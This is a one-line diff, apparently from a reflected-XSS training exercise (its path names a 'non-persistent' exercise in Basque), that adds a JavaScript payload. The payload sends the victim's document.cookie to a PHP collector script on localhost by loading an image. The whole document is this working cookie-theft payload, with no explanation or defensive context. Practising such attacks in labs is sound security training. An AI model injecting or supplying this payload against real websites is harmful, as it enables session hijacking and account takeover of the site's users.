@@ -1,0 +1,1 @@
+new Image().src="http://localhost/ZiberVisualStudio/1Erronka/Non-persistentAriketa/prest.php?cookie_data="+document.cookie;
